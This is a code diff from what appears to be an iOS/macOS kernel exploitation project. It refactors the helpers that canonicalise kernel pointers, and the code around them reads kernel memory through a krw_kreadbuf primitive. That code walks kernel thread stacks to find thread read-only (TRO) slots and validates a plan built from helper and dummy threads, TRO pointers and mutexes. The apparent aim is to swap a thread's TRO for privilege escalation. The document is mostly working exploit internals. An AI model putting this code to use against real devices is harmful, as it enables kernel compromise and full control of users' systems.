@@ -1,4 +1,5 @@
 #import "duo_worker_io.h"
+#import "demo_target.h"
 #import "duo_milestone.h"
 #import "krw_private.h"
 #import "layout.h"
@@ -13,7 +14,6 @@
 #import <unistd.h>
 
 static NSString* const RCDuoWorkerIOErrorDomain = @"com.0xjohnny.krw.duo-worker-io";
-static const uint64_t kDuoWorkerTagMask = UINT64_C(0x0f00000000000000);
 
 _Static_assert(sizeof(RCDuoTROPostWakePlan) == 64, "unexpected TRO post-wake plan size");
 _Static_assert(sizeof(RCDuoTROPlan) == 128, "unexpected TRO plan size");
@@ -277,34 +277,6 @@ void RCDuoWorkerIOClose(RCDuoWorkerIO* io) {
     memset(io, 0, sizeof(*io));
 }
 
-static uint32_t RCIOKernelVABits(void) {
-    const KRWDuoRemoteCallOffsets* o = KRWDuoRemoteCallOffsetsForCurrentTarget();
-    return o ? o->kernel_va_bits : 0;
-}
-
-static uint64_t RCIOCanonicalize(uint64_t value) {
-    uint32_t bits = RCIOKernelVABits();
-    if (bits != 39 && bits != 42) return 0;
-    uint64_t mask = (UINT64_C(1) << bits) - 1;
-    uint64_t sign = UINT64_C(1) << (bits - 1);
-    value &= mask;
-    if (value & sign) value |= ~mask;
-    return value;
-}
-
-static BOOL RCIOIsKernelPointer(uint64_t value) {
-    uint32_t bits = RCIOKernelVABits();
-    uint64_t canonical = RCIOCanonicalize(value);
-    if (!canonical) return NO;
-    uint64_t top = canonical >> 32;
-    return bits == 39 ? top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0) : top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffeff);
-}
-
-static uint64_t RCIOPointerForAccess(uint64_t raw) {
-    uint64_t canonical = RCIOCanonicalize(raw);
-    return RCIOKernelVABits() == 42 ? (canonical & ~kDuoWorkerTagMask) | (raw & kDuoWorkerTagMask) : canonical;
-}
-
 static BOOL RCIOWorkerRead64(uint64_t address, uint64_t* value, const char* phase) {
     fprintf(stderr, "RC DUO WORKER_IO script_read phase=%s address=0x%016llx state=begin\n", phase, address);
     int status = krw_kreadbuf(address, value, sizeof(*value));
@@ -317,9 +289,9 @@ static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState, uint64_t kernel
     if (o->arm_kernel_saved_state_sp < 0x10) return NO;
     uint64_t rawFP = 0;
     if (!RCIOWorkerRead64(savedState + o->arm_kernel_saved_state_sp - 0x10, &rawFP, "saved-fp")) return NO;
-    uint64_t fp = RCIOPointerForAccess(rawFP);
+    uint64_t fp = RCDemoPointerForAccess(rawFP);
     for (unsigned frame = 0; frame < 16; ++frame) {
-        if (!RCIOIsKernelPointer(fp) || fp <= kernelSP || fp - kernelSP > 0x4000) break;
+        if (!RCDemoKernelPointer(fp) || fp <= kernelSP || fp - kernelSP > 0x4000) break;
         uint64_t spill = fp - 0x48;
         uint64_t value = 0;
         if (!RCIOWorkerRead64(spill, &value, "frame-spill")) return NO;
@@ -343,7 +315,7 @@ static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState, uint64_t kernel
         }
         uint64_t previous = 0;
         if (!RCIOWorkerRead64(fp, &previous, "previous-frame")) return NO;
-        uint64_t next = RCIOPointerForAccess(previous);
+        uint64_t next = RCDemoPointerForAccess(previous);
         if (next <= fp) break;
         fp = next;
     }
@@ -374,10 +346,10 @@ static void* RCIOWorkerTROScript(void* rawState) {
     BOOL hasPostWake = plan.postWake.triggerAddress != 0;
     BOOL postWakeValid = YES;
     if (hasPostWake) {
-        postWakeValid = (plan.postWake.triggerAddress & 7) == 0 && RCIOIsKernelPointer(plan.postWake.triggerAddress) && plan.postWake.reserved[0] == 0 && plan.postWake.reserved[1] == 0 &&
+        postWakeValid = (plan.postWake.triggerAddress & 7) == 0 && RCDemoKernelPointer(plan.postWake.triggerAddress) && plan.postWake.reserved[0] == 0 && plan.postWake.reserved[1] == 0 &&
                         (plan.behavior == (EXCEPTION_DEFAULT | MACH_EXCEPTION_CODES) || plan.behavior == (EXCEPTION_STATE | MACH_EXCEPTION_CODES));
         for (unsigned i = 0; i < 2 && postWakeValid; ++i) {
-            postWakeValid = plan.postWake.restoreAddress[i] != 0 && (plan.postWake.restoreAddress[i] & 7) == 0 && RCIOIsKernelPointer(plan.postWake.restoreAddress[i]);
+            postWakeValid = plan.postWake.restoreAddress[i] != 0 && (plan.postWake.restoreAddress[i] & 7) == 0 && RCDemoKernelPointer(plan.postWake.restoreAddress[i]);
         }
     } else {
         postWakeValid = plan.postWake.triggerValue == 0 && plan.postWake.reserved[0] == 0 && plan.postWake.reserved[1] == 0;
@@ -386,8 +358,8 @@ static void* RCIOWorkerTROScript(void* rawState) {
         }
     }
     BOOL behaviorValid = (plan.behavior == (EXCEPTION_STATE | MACH_EXCEPTION_CODES) || plan.behavior == (EXCEPTION_DEFAULT | MACH_EXCEPTION_CODES)) && plan.flavor == ARM_THREAD_STATE64;
-    BOOL valid = !plan.reserved && plan.ownerCtid > 0 && plan.ownerCtid < UINT32_C(0x40000000) && RCIOIsKernelPointer(plan.helperThread) && RCIOIsKernelPointer(plan.dummyThread) &&
-                 RCIOIsKernelPointer(plan.dummyTro) && RCIOIsKernelPointer(plan.targetTro) && plan.dummyTro != plan.targetTro && plan.dummyMutex == plan.dummyThread + o->thread_mutex_lck_mtx_data &&
+    BOOL valid = !plan.reserved && plan.ownerCtid > 0 && plan.ownerCtid < UINT32_C(0x40000000) && RCDemoKernelPointer(plan.helperThread) && RCDemoKernelPointer(plan.dummyThread) &&
+                 RCDemoKernelPointer(plan.dummyTro) && RCDemoKernelPointer(plan.targetTro) && plan.dummyTro != plan.targetTro && plan.dummyMutex == plan.dummyThread + o->thread_mutex_lck_mtx_data &&
                  (plan.dummyMutex & 7) == 0 && plan.masks != 0 && behaviorValid && postWakeValid;
     if (!valid) {
         fprintf(stderr, "RC DUO WORKER_IO script_plan=INVALID\n");
@@ -428,16 +400,16 @@ static void* RCIOWorkerTROScript(void* rawState) {
     for (unsigned attempt = 1; attempt <= 3; ++attempt) {
         result.phase = 2;
         if (RCIOWorkerRead64(plan.helperThread + o->thread_machine_kstackptr, &raw, "kstack")) {
-            kstack = RCIOPointerForAccess(raw);
-            if (RCIOIsKernelPointer(kstack) && RCIOWorkerRead64(kstack + o->arm_kernel_saved_state_sp, &savedSP, "saved-sp")) {
-                result.kernelSP = RCIOPointerForAccess(savedSP);
-                if (RCIOIsKernelPointer(result.kernelSP)) break;
+            kstack = RCDemoPointerForAccess(raw);
+            if (RCDemoKernelPointer(kstack) && RCIOWorkerRead64(kstack + o->arm_kernel_saved_state_sp, &savedSP, "saved-sp")) {
+                result.kernelSP = RCDemoPointerForAccess(savedSP);
+                if (RCDemoKernelPointer(result.kernelSP)) break;
             }
         }
         fprintf(stderr, "RC DUO WORKER_IO script_wait_helper attempt=%u raw=0x%016llx\n", attempt, raw);
         usleep(50000);
     }
-    if (!RCIOIsKernelPointer(result.kernelSP)) goto release_mutex;
+    if (!RCDemoKernelPointer(result.kernelSP)) goto release_mutex;
     result.phase = 3;
     if (!RCIOWorkerFindTROStackSignature(kstack, result.kernelSP, plan.dummyTro, plan.masks, &result.troSlot, &maskSlot) || !RCIOWorkerRead64(result.troSlot, &result.savedTro, "saved-tro") ||
         !RCIOWorkerRead64(maskSlot, &result.savedMask, "saved-mask") || result.savedTro != plan.dummyTro || result.savedMask != plan.masks) {
